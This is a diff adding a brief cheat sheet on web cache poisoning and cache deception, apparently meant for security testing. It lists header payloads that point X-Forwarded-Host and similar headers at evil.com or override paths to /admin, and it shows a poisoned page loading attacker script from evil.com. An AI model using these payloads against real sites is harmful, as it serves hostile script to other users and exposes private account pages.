@@ -1,0 +1,19 @@
+# Web Cache Poisoning — get a shared cache to store your malicious response and serve it to others. Find unkeyed inputs, then poison.
+# --- Unkeyed header probes (add these; see if they reflect AND get cached) ---
+X-Forwarded-Host: evil.com
+X-Forwarded-Scheme: nothttps
+X-Forwarded-Proto: http
+X-Host: evil.com
+X-Forwarded-Server: evil.com
+X-Original-URL: /admin
+X-Rewrite-URL: /admin
+X-Forwarded-Port: 1337
+# --- Cache buster so you don't poison real users during testing ---
+# GET /?cb=RANDOM  and keep the header; confirm reflection, then check X-Cache: hit
+# --- Response header to watch ---
+# X-Cache: miss  -> then hit   (Age:, Cache-Control:, CF-Cache-Status:)
+# --- Classic impact: reflected X-Forwarded-Host rewrites an absolute URL (script src) ---
+# GET / with  X-Forwarded-Host: evil.com   -> cached page loads //evil.com/script.js
+# --- Cache deception: trick the cache into storing a private page ---
+# GET /account/profile.css   (app serves profile, cache stores *.css publicly)
+# Tool: Burp "Param Miner" (guess unkeyed headers/params)
